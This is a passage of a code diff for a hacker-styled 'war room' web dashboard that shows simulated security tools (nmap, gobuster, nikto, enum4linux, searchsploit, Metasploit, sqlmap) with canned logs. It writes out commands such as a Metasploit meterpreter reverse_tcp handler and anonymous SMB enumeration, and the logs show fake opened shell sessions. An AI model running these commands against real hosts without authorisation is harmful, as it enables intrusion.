+            <span>GRID: <strong>ONLINE</strong></span>
         </div>
-
-        <!-- Header -->
-        <div class="page-header">
-            <div>
-                <h1 class="page-title">SYSTEM <span>MODULES</span> // WAR ROOM CONSOLE</h1>
-                <p class="page-subtitle">> Select any framework to mount active telemetry, dependencies, and automated execution scripts.</p>
-            </div>
+        <div class="telemetry-item">
+            <span class="pulse-dot cyan"></span>
+            <span>UPLINK: <strong id="telemetryLatency">24ms</strong></span>
         </div>
+        <div class="telemetry-item">
+            <span>MODULES: <strong style="color: var(--accent);">16 DEPLOYED</strong></span>
+        </div>
+        <div class="telemetry-item">
+            <span>INTERFACE: <strong id="screenModeTag" style="color: var(--cyan);">DESKTOP HUD</strong></span>
+        </div>
+        <div class="telemetry-item" style="margin-left: auto;">
+            <span>ACTIVE CONTEXT: <strong id="currentModuleTelemetry" style="color: var(--accent);">ai_core</strong></span>
+        </div>
+    </div>
 
-        <!-- Category Filters -->
-        <div class="filter-controls">
-            <div class="category-tabs">
-                <button class="tab-btn active" onclick="filterCategory('all', this)">ALL_MODULES [16]</button>
-                <button class="tab-btn" onclick="filterCategory('core', this)">NEURAL_AI</button>
-                <button class="tab-btn" onclick="filterCategory('defensive', this)">RECON & AUDIT</button>
-                <button class="tab-btn" onclick="filterCategory('offensive', this)">RED-TEAM OPS</button>
-                <button class="tab-btn" onclick="filterCategory('custom', this)">DX08 ENGINES</button>
-                <button class="tab-btn" onclick="filterCategory('advanced', this)">TUNNEL & INJECTION</button>
+    <!-- MOBILE VIEW SWITCHER TABS (Auto-activates on screens <= 992px) -->
+    <div class="mobile-nav-tabs" id="mobileNavTabs">
+        <button class="mobile-tab-btn active" id="mobTabModules" onclick="switchMobileTab('modules')">
+            <span class="pulse-dot"></span> 📂 MODULES (16)
+        </button>
+        <button class="mobile-tab-btn" id="mobTabConsole" onclick="switchMobileTab('console')">
+            <span class="pulse-dot cyan"></span> ⚡ LIVE TERMINAL & HUD
+        </button>
+    </div>
+
+    <!-- MAIN TWO-COLUMN WAR ROOM LAYOUT -->
+    <div class="main-layout mobile-view-modules" id="mainLayout">
+
+        <!-- LEFT COLUMN: Module & Labs Selector -->
+        <aside class="modules-panel" id="modulesPanel">
+            <div class="panel-header">
+                <div class="panel-title">
+                    <span>SECURITY ARSENAL</span>
+                </div>
+                <span id="moduleCount" style="font-size: 10px; color: var(--text-muted);">16 / 16 READY</span>
             </div>
+
             <div class="search-box">
-                <input type="text" id="searchInput" placeholder="Filter module or syntax..." oninput="handleSearch()">
+                <input type="text" id="searchInput" placeholder="Filter tools, payloads, exploits..." oninput="filterModules()">
             </div>
-        </div>
 
-        <!-- Workspace Grid -->
-        <div class="workspace">
-            <!-- Left Modules List -->
-            <div class="modules-panel" id="modulesList"></div>
+            <div class="category-chips">
+                <button class="chip active" onclick="setCategory('all', this)">ALL (16)</button>
+                <button class="chip" onclick="setCategory('core', this)">CORE AI</button>
+                <button class="chip" onclick="setCategory('defensive', this)">RECON & DEF</button>
+                <button class="chip" onclick="setCategory('offensive', this)">EXPLOIT & OFF</button>
+                <button class="chip" onclick="setCategory('custom', this)">CUSTOM OPS</button>
+                <button class="chip" onclick="setCategory('advanced', this)">ADVANCED</button>
+            </div>
 
-            <!-- Right Terminal HUD -->
-            <div class="display-column">
-                <div class="terminal-shell">
-                    <div class="terminal-bar">
-                        <div class="terminal-dots">
-                            <span class="dot dot-red"></span>
-                            <span class="dot dot-yellow"></span>
-                            <span class="dot dot-green"></span>
-                        </div>
-                        <div class="terminal-title" id="terminalHeader">root@DARKXCYBERXZ08:~# [ACTIVE CONSOLE]</div>
-                        <div class="terminal-actions">
-                            <button class="action-btn" onclick="copyTerminalOutput()">COPY LOGS</button>
-                            <button class="action-btn" onclick="downloadCurrentScript()">DOWNLOAD SCRIPT</button>
-                            <button class="action-btn" onclick="clearTerminal()">CLEAR</button>
-                        </div>
+            <div class="modules-list" id="modulesList">
+                <!-- Injected via JavaScript -->
+            </div>
+        </aside>
+
+        <!-- RIGHT COLUMN: Active Console, Terminal & Parameter Inspector -->
+        <main class="console-panel" id="consolePanel">
+            
+            <!-- Module Hero Header -->
+            <div class="module-hero">
+                <div class="hero-left">
+                    <h1 id="heroTitle">DX08 NEURAL AI CORE <span class="module-tag tag-core" id="heroBadge">SYSTEM CORE</span></h1>
+                    <p id="heroDesc">Autonomous local intelligence engine providing contextual security telemetry, rule evaluation, and proactive threat response vector analysis.</p>
+                </div>
+                <div class="hero-meta">
+                    <div class="meta-tag">ENGINE: <span id="heroEngine">LOCAL-V1.4</span></div>
+                    <div class="meta-tag">PRIVILEGE: <span id="heroPriv">ROOT / UID 0</span></div>
+                </div>
+            </div>
+
+            <!-- Command Action Bar -->
+            <div class="command-bar">
+                <div class="command-header">
+                    <span>EXECUTION SYNTAX // CLI PREVIEW</span>
+                    <div class="command-actions">
+                        <button class="action-btn" onclick="copyCommand()">
+                            <span>📋 COPY COMMAND</span>
+                        </button>
+                        <button class="action-btn" onclick="clearTerminal()">
+                            <span>🧹 CLEAR CONSOLE</span>
+                        </button>
+                        <button class="action-btn run-btn" id="runBtn" onclick="runExecution()">
+                            <span>⚡ EXECUTE AUDIT</span>
+                        </button>
                     </div>
-                    <pre class="terminal-output" id="terminalOutput">> [READY] Terminal stream ready. Select any module...</pre>
-                    
-                    <!-- Interactive CLI Input -->
-                    <div class="terminal-cli-input">
-                        <span class="cli-prompt">root@DX08:~#</span>
-                        <input type="text" class="cli-input" id="cliCommandInput" placeholder="Type 'help', 'tools', 'mount <name>', or 'clear'..." onkeydown="handleCliCommand(event)">
+                </div>
+                <div class="cmd-preview">
+                    <code id="commandPreview">python3 dx08_ai_engine.py --mode=audit --telemetry=realtime --heuristic=strict</code>
+                    <span style="font-size: 10px; color: var(--text-muted);" id="syntaxTag">READY</span>
+                </div>
+            </div>
+
+            <!-- Terminal Window -->
+            <div class="terminal-container">
+                <div class="terminal-header">
+                    <div class="terminal-dots">
+                        <span></span><span></span><span></span>
+                    </div>
+                    <div>DARKXCYBERXZ08 TERMINAL BUFFER (TTY-1)</div>
+                    <div id="terminalStatus" style="color: var(--accent);">READY</div>
+                </div>
+
+                <div class="terminal-body" id="terminalBody">
+                    <div class="log-line">
+                        <span class="log-time">[BOOT]</span>
+                        <span class="log-text log-success">SYSTEM KERNEL INITIALIZED: DARKXCYBERXZ08 DEFENSE & OFFENSIVE MATRIX.</span>
+                    </div>
+                    <div class="log-line">
+                        <span class="log-time">[INIT]</span>
+                        <span class="log-text log-info">Interactive telemetry stream bound to local tty. Audio synthesis active.</span>
+                    </div>
+                    <div class="log-line">
+                        <span class="log-time">[READY]</span>
+                        <span class="log-text log-dim">Select an operational tool from the left panel or input direct commands below.</span>
                     </div>
                 </div>
 
-                <!-- Info Cards -->
-                <div class="info-grid">
-                    <div class="info-card">
-                        <div class="info-card-header">RUNTIME SETUP & EXCEPTION FIXES</div>
-                        <div class="guide-box" id="guideSetup">Select a module to inspect setup directives.</div>
-                        <div class="guide-box troubleshoot-box" id="guideTroubleshoot">Technical error logs and resolution commands will mount here.</div>
-                    </div>
-                    <div class="info-card">
-                        <div class="info-card-header">AUDIT IMPACT & DEFENSIVE MITIGATION</div>
-                        <div class="guide-box impact-box" id="guideImpact">Security analysis and defensive hardening procedures.</div>
-                    </div>
+                <!-- Direct Command Line Input -->
+                <div class="cli-prompt-container">
+                    <span class="cli-symbol">dx08@root:~#</span>
+                    <input type="text" class="cli-input" id="cliInput" placeholder="Enter command (e.g. help, scan, clear, mount nmap)..." onkeydown="handleCliInput(event)">
                 </div>
             </div>
-        </div>
-    </main>
+
+            <!-- Diagnostics / Flags Drawer -->
+            <div class="diagnostics-drawer">
+                <div class="drawer-title">
+                    <span>ARGUMENT INSPECTOR & RUNTIME FLAGS</span>
+                    <span id="paramCountTag">4 PARAMETERS DETECTED</span>
+                </div>
+                <div class="params-grid" id="paramsGrid">
+                    <!-- Populated dynamically -->
+                </div>
+            </div>
+
+        </main>
+    </div>
 
     <script>
-        // Web Audio API Cyber SFX Generator (Zero External MP3 Files Needed)
+        /* ==========================================================
+           AUDIO SYNTHESIZER ENGINE (Web Audio API)
+           ========================================================== */
+        let audioEnabled = true;
         let audioCtx = null;
-        let sfxEnabled = true;
 
-        function playBeep(freq = 800, type = 'sine', duration = 0.05) {
-            if (!sfxEnabled) return;
-            try {
-                if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-                if (audioCtx.state === 'suspended') audioCtx.resume();
-                const osc = audioCtx.createOscillator();
-                const gain = audioCtx.createGain();
-                osc.type = type;
-                osc.frequency.value = freq;
-                gain.gain.setValueAtTime(0.04, audioCtx.currentTime);
-                gain.gain.exponentialRampToValueAtTime(0.0001, audioCtx.currentTime + duration);
-                osc.connect(gain);
-                gain.connect(audioCtx.destination);
-                osc.start();
-                osc.stop(audioCtx.currentTime + duration);
-            } catch (e) {}
+        function initAudio() {
+            if (!audioCtx) {
+                const AudioContext = window.AudioContext || window.webkitAudioContext;
+                if (AudioContext) audioCtx = new AudioContext();
+            }
+        }
+
+        function playSfx(type) {
+            if (!audioEnabled) return;
+            initAudio();
+            if (!audioCtx) return;
+
+            const now = audioCtx.currentTime;
+            const osc = audioCtx.createOscillator();
+            const gain = audioCtx.createGain();
+            osc.connect(gain);
+            gain.connect(audioCtx.destination);
+
+            if (type === 'click') {
+                osc.type = 'sine';
+                osc.frequency.setValueAtTime(850, now);
+                osc.frequency.exponentialRampToValueAtTime(320, now + 0.04);
+                gain.gain.setValueAtTime(0.08, now);
+                gain.gain.exponentialRampToValueAtTime(0.001, now + 0.04);
+                osc.start(now);
+                osc.stop(now + 0.04);
+            } else if (type === 'exec') {
+                osc.type = 'sawtooth';
+                osc.frequency.setValueAtTime(220, now);
+                osc.frequency.exponentialRampToValueAtTime(880, now + 0.12);
+                gain.gain.setValueAtTime(0.12, now);
+                gain.gain.exponentialRampToValueAtTime(0.001, now + 0.12);
+                osc.start(now);
+                osc.stop(now + 0.12);
+            } else if (type === 'stream') {
+                osc.type = 'triangle';
+                osc.frequency.setValueAtTime(1200 + Math.random() * 400, now);
+                gain.gain.setValueAtTime(0.015, now);
+                gain.gain.exponentialRampToValueAtTime(0.001, now + 0.02);
+                osc.start(now);
+                osc.stop(now + 0.02);
+            }
         }
 
         function toggleAudio() {
-            sfxEnabled = !sfxEnabled;
-            document.getElementById('sfxToggle').innerText = sfxEnabled ? "[SFX: ACTIVE]" : "[SFX: MUTED]";
-            if (sfxEnabled) playBeep(1200, 'square', 0.08);
+            audioEnabled = !audioEnabled;
+            const btn = document.getElementById('sfxToggle');
+            if (btn) {
+                btn.textContent = audioEnabled ? '[SFX: ACTIVE]' : '[SFX: MUTED]';
+                btn.classList.toggle('active', audioEnabled);
+            }
+            if (audioEnabled) playSfx('click');
         }
 
-        // Live Telemetry Jitter Effect
-        setInterval(() => {
-            const p = Math.floor(Math.random() * 8) + 11;
-            document.getElementById('hudPing').innerText = `${p}ms [STABLE]`;
-        }, 3000);
-
-        // System Database
+        /* ==========================================================
+           16 SECURITY MODULES ARSENAL DATABASE
+           ========================================================== */
         const DB = {
             ai_core: {
-                name: "DX08 Neural AI Core",
-                category: "core",
-                tag: "core",
-                desc: "Autonomous reasoning engine for network triage, log aggregation, and anomaly triage automation.",
-                output: `[+] Booting DX08 Neural Core v4.2...\n[*] Memory pool: 16384MB Allocated (CUDA Compute: Enabled)\n[*] Model weights: loaded /opt/dx08/weights/neural_core.bin\n[*] Binding local inference pipeline: unix:///var/run/dx08_core.sock\n[*] Ingesting system telemetry...\n[+] Socket initialized on /var/run/dx08_core.sock\n[+] All heuristic nodes operational.`,
-                setup: `git clone https://github.com/darkxcyberxz08/ai-core.git\ncd ai-core\npython3 -m venv venv\nsource venv/bin/activate\npip install torch transformers fastapi uvicorn`,
-                troubleshoot: `ERROR: CUDA out of memory on device 0.\nFIX: export PYTORCH_CUDA_ALLOC_CONF=max_split_size_mb:128 && ulimit -v unlimited\nERROR: Socket permission denied: /var/run/dx08_core.sock\nFIX: sudo chmod 660 /var/run/dx08_core.sock && sudo chown root:adm /var/run/dx08_core.sock`,
-                impact: `IMPACT: Ingests unstructured syslog streams and surfaces unauthorized connection patterns.\nREMEDIATION: Enforce strict IPC permissions and mutual TLS on external REST inference endpoints.`,
-                script: `#!/usr/bin/env python3\nimport socket\ns = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\ns.bind(('127.0.0.1', 9999))\ns.listen(5)\nprint("[+] Listener active on port 9999")\n`
+                id: 'ai_core',
+                name: 'DX08 Neural AI Core',
+                category: 'core',
+                badge: 'SYSTEM CORE',
+                tagClass: 'tag-core',
+                engine: 'NEURAL-V2.1',
+                privilege: 'UID 0 / KERNEL',
+                desc: 'Autonomous local intelligence engine providing contextual security telemetry, rule evaluation, and proactive threat response vector analysis.',
+                command: 'python3 dx08_ai_engine.py --mode=audit --telemetry=realtime --heuristic=strict',
+                params: [
+                    { flag: '--mode=audit', desc: 'Activates deep inspection mode scanning memory spaces and socket maps.' },
+                    { flag: '--telemetry=realtime', desc: 'Pipes live metric feeds directly into HUD telemetry channel.' },
+                    { flag: '--heuristic=strict', desc: 'Enforces high-confidence behavioral pattern matching for process trees.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[AI_CORE] Initializing Neural Network Tensor Matrix weights...' },
+                    { time: '00:02', type: 'info', text: '[AI_CORE] Hooking live telemetry from network interfaces eth0, wlan0...' },
+                    { time: '00:03', type: 'success', text: '[AI_CORE] Heuristic engine configured: STRICT. Baseline entropy: 0.0142.' },
+                    { time: '00:04', type: 'dim', text: '[AI_CORE] Scanning local processes for execution anomalies...' },
+                    { time: '00:05', type: 'success', text: '[AI_CORE] Audit complete. Zero hostile process hooks detected in namespace.' }
+                ]
             },
             nmap: {
-                name: "Nmap Network Scanner",
-                category: "defensive",
-                tag: "defensive",
-                desc: "Industry standard network discovery, port scanning, and OS/service fingerprinting utility.",
-                output: `Starting Nmap 7.94 ( https://nmap.org ) at 2025-01-15 04:20 UTC\nNmap scan report for 192.168.1.105\nHost is up (0.0012s latency).\nNot shown: 994 closed tcp ports (reset)\nPORT     STATE SERVICE       VERSION\n22/tcp   open  ssh           OpenSSH 8.9p1 Ubuntu 3ubuntu0.1\n80/tcp   open  http          nginx 1.18.0 (Ubuntu)\n443/tcp  open  ssl/http      nginx 1.18.0 (Ubuntu)\n3306/tcp open  mysql         MySQL 8.0.32\nNmap done: 1 IP address (1 host up) scanned in 4.18 seconds`,
-                setup: `sudo apt-get update\nsudo apt-get install -y nmap\nnmap --version`,
-                troubleshoot: `ERROR: Host unreachable / ICMP Echo request dropped.\nFIX: Pass unpinged SYN flag: nmap -sS -Pn -p- -T4 --min-rate 1000 192.168.1.105\nERROR: Operation not permitted (pcap open raw socket failure).\nFIX: Set capabilities: sudo setcap cap_net_raw,cap_net_admin,cap_net_bind_service+eip $(which nmap)`,
-                impact: `IMPACT: Identifies unauthorized exposed services and outdated version footprints.\nREMEDIATION: Enforce default-deny firewall policies on WAN interfaces via iptables or ufw.`,
-                script: `#!/usr/bin/env bash\nTARGET="127.0.0.1"\nsudo nmap -sS -sV -T4 -p 1-10000 "$TARGET" -oN scan_output.txt\n`
+                id: 'nmap',
+                name: 'Nmap Network Scanner',
+                category: 'defensive',
+                badge: 'RECON',
+                tagClass: 'tag-defensive',
+                engine: 'NMAP v7.94',
+                privilege: 'RAW SOCKET / ROOT',
+                desc: 'Network discovery and vulnerability auditing engine using stealth SYN scanning, remote OS fingerprinting, and NSE script execution.',
+                command: 'nmap -sS -sV -O -p- -T4 10.0.0.1/24 --script=vuln -oN audit_recon.log',
+                params: [
+                    { flag: '-sS', desc: 'TCP SYN stealth scanning without completing three-way handshake.' },
+                    { flag: '-sV -O', desc: 'Banner grabbing for service versions and TCP stack OS fingerprinting.' },
+                    { flag: '-p-', desc: 'Full port spectrum probe across all 65,535 TCP ports.' },
+                    { flag: '--script=vuln', desc: 'Executes standard Nmap Scripting Engine CVE vulnerability checks.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: 'Starting Nmap 7.94 ( https://nmap.org ) at ' + new Date().toUTCString() },
+                    { time: '00:02', type: 'info', text: 'Initiating SYN Stealth Scan against subnet 10.0.0.1/24 [65535 ports]' },
+                    { time: '00:03', type: 'success', text: 'Discovered open port 22/tcp on 10.0.0.45 (OpenSSH 8.9p1 Ubuntu)' },
+                    { time: '00:04', type: 'success', text: 'Discovered open port 80/tcp on 10.0.0.45 (nginx 1.18.0)' },
+                    { time: '00:05', type: 'warning', text: 'Discovered open port 445/tcp on 10.0.0.88 (Microsoft-DS smb)' },
+                    { time: '00:06', type: 'success', text: 'Nmap done: 256 IP addresses (3 hosts up) scanned in 14.28 seconds.' }
+                ]
             },
             gobuster: {
-                name: "Gobuster URI Bruter",
-                category: "defensive",
-                tag: "defensive",
-                desc: "High-concurrency directory, DNS subdomain, and virtual host enumeration tool in Go.",
-                output: `===============================================================\nGobuster v3.6\n[+] Url:                     http://192.168.1.105\n[+] Method:                  GET\n[+] Threads:                 30\n[+] Wordlist:                /usr/share/wordlists/dirb/common.txt\n===============================================================\n/admin                (Status: 301) [Size: 178]\n/assets               (Status: 301) [Size: 178]\n/api/v1               (Status: 200) [Size: 45]\n/login                (Status: 200) [Size: 1842]\n/robots.txt           (Status: 200) [Size: 84]\n===============================================================`,
-                setup: `sudo apt install gobuster -y\ngo install github.com/OJ/gobuster/v3@latest`,
-                troubleshoot: `ERROR: open /usr/share/wordlists/dirb/common.txt: no such file or directory\nFIX: sudo apt-get install -y seclists dirb\nERROR: net/http: TLS handshake timeout / connection reset by peer\nFIX: Throttle request concurrency: gobuster dir -u <url> -w <wordlist> -t 10 --delay 150ms`,
-                impact: `IMPACT: Maps unlinked backend directories, staging instances, and source backups (.git, .env).\nREMEDIATION: Restrict sensitive internal paths using Nginx location blocks and require auth tokens.`,
-                script: `#!/usr/bin/env bash\nURL="http://127.0.0.1"\ngobuster dir -u "$URL" -w /usr/share/wordlists/dirb/common.txt -t 25 -o dirs.txt\n`
+                id: 'gobuster',
+                name: 'Gobuster Dir & DNS Enumerator',
+                category: 'defensive',
+                badge: 'DIR ENUM',
+                tagClass: 'tag-defensive',
+                engine: 'GOBUSTER v3.6',
+                privilege: 'STANDARD USER',
+                desc: 'High-speed URI and DNS subdomain brute-forcer written in Go for mapping unlinked endpoints, hidden administrative interfaces, and virtual hosts.',
+                command: 'gobuster dir -u https://target.lan -w /usr/share/wordlists/dirbuster/common.txt -t 50 -x php,html,js,json',
+                params: [
+                    { flag: 'dir -u [target]', desc: 'Directs directory/file brute-forcing against specified endpoint.' },
+                    { flag: '-w [wordlist]', desc: 'Supplies target vocabulary dictionary for path resolution.' },
+                    { flag: '-t 50', desc: 'Executes 50 concurrent goroutines for maximum throughput.' },
+                    { flag: '-x [ext]', desc: 'Appends target file extensions to every wordlist entry.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[+] Url:                     https://target.lan' },
+                    { time: '00:02', type: 'info', text: '[+] Threads:                 50' },
+                    { time: '00:03', type: 'success', text: '===============================================================' },
+                    { time: '00:04', type: 'success', text: '/admin                (Status: 301) [Size: 178] [--> /admin/]' },
+                    { time: '00:05', type: 'success', text: '/api/v1               (Status: 200) [Size: 4210]' },
+                    { time: '00:06', type: 'warning', text: '/.env                 (Status: 200) [Size: 840] [SENSITIVE CONFIG]' },
+                    { time: '00:07', type: 'success', text: 'Finished parsing 14,320 wordlist records.' }
+                ]
             },
             nikto: {
-                name: "Nikto Web Vulnerability Scanner",
-                category: "defensive",
-                tag: "defensive",
-                desc: "Performs comprehensive web server tests for dangerous files, outdated software, and misconfigurations.",
-                output: `- Nikto v2.5.0\n+ Target IP:          192.168.1.105\n+ Target Port:        443 (SSL)\n+ Server: nginx/1.18.0 (Ubuntu)\n+ The anti-clickjacking X-Frame-Options header is not present.\n+ The X-Content-Type-Options header is not set.\n+ Root endpoint exposes unauthenticated debug metrics.\n+ 7544 requests: 0 error(s) and 3 items identified on host`,
-                setup: `sudo apt install nikto -y\nnikto -update`,
-                troubleshoot: `ERROR: SSL negotiation failed / handshake reset.\nFIX: Force modern TLS cipher suites: nikto -h <target> -port 443 -ssl -sslgradual\nERROR: HTTP Proxy routing timeout.\nFIX: Pass proxy parameter: nikto -h <target> -useproxy http://127.0.0.1:8080`,
-                impact: `IMPACT: Identifies absent security response headers and vulnerable embedded server engines.\nREMEDIATION: Inject HSTS, Content-Security-Policy, and X-Frame-Options in web gateway configurations.`,
-                script: `#!/usr/bin/env bash\nnikto -h "http://localhost" -Tuning 123bde -output nikto_report.txt\n`
+                id: 'nikto',
+                name: 'Nikto Web Vulnerability Scanner',
+                category: 'defensive',
+                badge: 'WEB VULN',
+                tagClass: 'tag-defensive',
+                engine: 'NIKTO v2.5',
+                privilege: 'STANDARD USER',
+                desc: 'Web server security scanner identifying outdated server installations, dangerous files, misconfigurations, and known exploit vectors.',
+                command: 'nikto -h https://target.lan -ssl -Tuning 123bde -C all',
+                params: [
+                    { flag: '-h [host]', desc: 'Specifies target domain or IPv4/IPv6 host destination.' },
+                    { flag: '-ssl', desc: 'Enforces TLS encryption on all outbound probe requests.' },
+                    { flag: '-Tuning [flags]', desc: 'Filters scan tests to injection, misconfig, and information disclosure.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '- Nikto v2.5.0 / Target IP: 10.0.0.45 / Port: 443' },
+                    { time: '00:02', type: 'warning', text: '+ Server: Apache/2.4.41 (Ubuntu) appears to be outdated.' },
+                    { time: '00:03', type: 'danger', text: '+ Cookie session_id created without the Secure flag set.' },
+                    { time: '00:04', type: 'warning', text: '+ The anti-clickjacking X-Frame-Options header is not present.' },
+                    { time: '00:05', type: 'success', text: '+ End of scan: 18 items reported for hardening.' }
+                ]
             },
             enum4linux: {
-                name: "enum4linux SMB Enumerator",
-                category: "defensive",
-                tag: "defensive",
-                desc: "Extracts shares, usernames, password policies, and domain info from Windows/Samba targets.",
-                output: `Starting enum4linux v0.9.1\nTarget ........... 192.168.1.110\nWorkgroup ........ WORKGROUP\n[+] Session Check: Success\n[+] Attempting to map shares on 192.168.1.110\n//192.168.1.110/IPC$      Mapping: OK   Listing: DENIED\n//192.168.1.110/public    Mapping: OK   Listing: OK (Anonymous Read)\n[+] Found user: Administrator (RID: 500)\n[+] Found user: auditor (RID: 1001)`,
-                setup: `sudo apt install enum4linux smbclient samba-common-bin -y`,
-                troubleshoot: `ERROR: NT_STATUS_ACCESS_DENIED on anonymous IPC connection.\nFIX: Specify domain credentials: enum4linux -u 'operator' -p 'P@ssword1' 192.168.1.110\nERROR: Protocol negotiation failed (SMBv1 disabled by remote host).\nFIX: Force modern dialect: smbclient -L //192.168.1.110 --option='client min protocol=SMB2'`,
-                impact: `IMPACT: Exposes anonymous share read permissions and Domain RID user accounts.\nREMEDIATION: Set 'restrict anonymous = 2' in smb.conf and restrict TCP port 445 to VPN boundaries.`,
-                script: `#!/usr/bin/env bash\nenum4linux -a "127.0.0.1" > smb_enum.txt\n`
+                id: 'enum4linux',
+                name: 'Enum4linux SMB Auditor',
+                category: 'defensive',
+                badge: 'SMB ENUM',
+                tagClass: 'tag-defensive',
+                engine: 'ENUM4LINUX-NG',
+                privilege: 'STANDARD USER',
+                desc: 'Windows and Samba information enumeration utility retrieving share lists, password policies, group memberships, and usernames over IPC$ and RPC.',
+                command: 'enum4linux -a -u "guest" -p "" 10.0.0.88',
+                params: [
+                    { flag: '-a', desc: 'Executes all enumeration sweeps including shares, users, and policy.' },
+                    { flag: '-u/-p', desc: 'Provides credential context (anonymous null-session authentication).' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: 'Starting enum4linux scan on 10.0.0.88' },
+                    { time: '00:02', type: 'success', text: '[+] Target OS: Windows Server 2019 Standard (Build 17763)' },
+                    { time: '00:03', type: 'success', text: '[+] IPC$ Null Session connection: SUCCESS' },
+                    { time: '00:04', type: 'warning', text: '[+] Share: \\\\10.0.0.88\\SharedBackup [READ ACCESS: ANONYMOUS]' },
+                    { time: '00:05', type: 'dim', text: 'Completed extraction of Active Directory domain SID.' }
+                ]
             },
             searchsploit: {
-                name: "Exploit-DB SearchSploit",
-                category: "defensive",
-                tag: "defensive",
-                desc: "Command-line search engine for Exploit Database archives and vulnerability papers.",
-                output: `--------------------------------------------------------- ---------------------------------\n Exploit Title                                           |  Path\n--------------------------------------------------------- ---------------------------------\n OpenSSH 8.9p1 - RegreSSHion Remote Code Execution        | linux/remote/52009.py\n Nginx 1.18.0 - Buffer Overflow (PoC)                    | linux/remote/49211.c\n Linux Kernel 5.15 - OverlayFS Local Privilege Escalation | linux/local/51523.txt\n--------------------------------------------------------- ---------------------------------`,
-                setup: `sudo apt update && sudo apt install exploitdb -y\nsearchsploit -u`,
-                troubleshoot: `ERROR: Local git mirror sync failure during searchsploit -u.\nFIX: sudo git -C /opt/exploitdb fetch --all && sudo git -C /opt/exploitdb reset --hard origin/master\nERROR: Terminfo output display broken.\nFIX: Pass exact title lookup flag: searchsploit -t "Apache 2.4" --colour`,
-                impact: `IMPACT: Quickly maps service banner versioning directly to known CVEs.\nREMEDIATION: Implement automated package update routines on server instances.`,
-                script: `#!/usr/bin/env bash\nsearchsploit "openssh" --colour\n`
+                id: 'searchsploit',
+                name: 'SearchSploit Exploit Indexer',
+                category: 'defensive',
+                badge: 'EXPLOIT-DB',
+                tagClass: 'tag-defensive',
+                engine: 'OFFSEC DB v2024.1',
+                privilege: 'STANDARD USER',
+                desc: 'Local offline search query engine for Exploit-Database, providing immediate vulnerability mapping for identified software versions and CVEs.',
+                command: 'searchsploit OpenSSH 8.9 --colour --json',
+                params: [
+                    { flag: '[query]', desc: 'Software title and version string to search across database entries.' },
+                    { flag: '--colour', desc: 'Formats output with high-visibility exploit categorization.' },
+                    { flag: '--json', desc: 'Dumps structured JSON for programmatic downstream pipeline integration.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: 'Querying local Exploit-Database git index...' },
+                    { time: '00:02', type: 'success', text: 'OpenSSH 8.9p1 - RegreSSHion Remote Code Execution | linux/remote/51522.py' },
+                    { time: '00:03', type: 'info', text: 'Path: /usr/share/exploitdb/exploits/linux/remote/51522.py' },
+                    { time: '00:04', type: 'dim', text: 'Zero cloud latency: Exploit archive verified in local storage.' }
+                ]
             },
             metasploit: {
-                name: "Metasploit Framework",
-                category: "offensive",
-                tag: "offensive",
-                desc: "Full-scale penetration testing platform for vulnerability validation, listener setup, and triage.",
-                output: `       =[ metasploit v6.3.28-dev                          ]\n+ -- --=[ 2341 exploits - 1218 auxiliary - 413 post       ]\n+ -- --=[ 1387 payloads - 46 encoders - 11 nops           ]\n\nmsf6 > use exploit/multi/handler\nmsf6 exploit(multi/handler) > set LHOST 0.0.0.0\nLHOST => 0.0.0.0\nmsf6 exploit(multi/handler) > set LPORT 4444\nLPORT => 4444\nmsf6 exploit(multi/handler) > run\n[*] Started reverse TCP handler on 0.0.0.0:4444\n[*] Daemon listening for incoming socket sessions...`,
-                setup: `curl -s https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall\nchmod 755 msfinstall\n./msfinstall\nmsfdb init`,
-                troubleshoot: `ERROR: Failed to connect to database: Connection refused on port 5432.\nFIX: sudo systemctl restart postgresql && msfdb reinit\nERROR: Handler bind failed: Address already in use on 0.0.0.0:4444\nFIX: sudo fuser -k 4444/tcp or assign another listener port (e.g., LPORT 8443)`,
-                impact: `IMPACT: Verifies network exploitability and payload delivery across tested targets.\nREMEDIATION: Deploy network intrusion detection systems (IDS) and terminate unrecognized external reverse shells.`,
-                script: `use exploit/multi/handler\nset PAYLOAD linux/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j\n`
+                id: 'metasploit',
+                name: 'Metasploit Framework',
+                category: 'offensive',
+                badge: 'EXPLOIT HUD',
+                tagClass: 'tag-offensive',
+                engine: 'MSFCONSOLE v6.4',
+                privilege: 'ROOT / GUEST AGENT',
+                desc: 'Full-spectrum penetration testing framework facilitating exploit verification, modular payload construction, and post-exploitation session orchestration.',
+                command: 'msfconsole -q -x "use exploit/multi/handler; set PAYLOAD linux/x64/meterpreter/reverse_tcp; set LHOST 10.0.0.2; set LPORT 4444; run"',
+                params: [
+                    { flag: '-q', desc: 'Quiet boot mode bypassing framework ASCII banners.' },
+                    { flag: '-x [cmd]', desc: 'Supplies initial inline execution chain to msfconsole runtime.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[*] Starting reverse TCP handler on 10.0.0.2:4444' },
+                    { time: '00:02', type: 'info', text: '[*] Listening for ingress shell connections...' },
+                    { time: '00:03', type: 'success', text: '[*] Sending stage (3046756 bytes) to 10.0.0.45' },
+                    { time: '00:04', type: 'success', text: '[*] Meterpreter session 1 opened (10.0.0.2:4444 -> 10.0.0.45:51280)' },
+                    { time: '00:05', type: 'warning', text: 'meterpreter > sysinfo -> Linux ubuntu 5.15.0-88-generic x86_64' }
+                ]
             },
             sqlmap: {
-                name: "SQLMap Injection Auditor",
-                category: "offensive",
-                tag: "offensive",
-                desc: "Automates SQL injection discovery and database management system footprinting.",
-                output: `        ___
-       __H__
- ___ ___["]_____ ___ ___  {1.7.11#stable}
-|_ -| . [']     | .'| . |
-|___|_  [.]_|_|_|__,|  _|
-      |_|V...       |_|   https://sqlmap.org
-
-[12:00:01] [INFO] testing connection to target endpoint
-[12:00:02] [INFO] checking if target is protected by WAF/IPS
-[12:00:02] [INFO] testing parameter 'id' (GET)
-[12:00:03] [INFO] parameter 'id' is dynamic
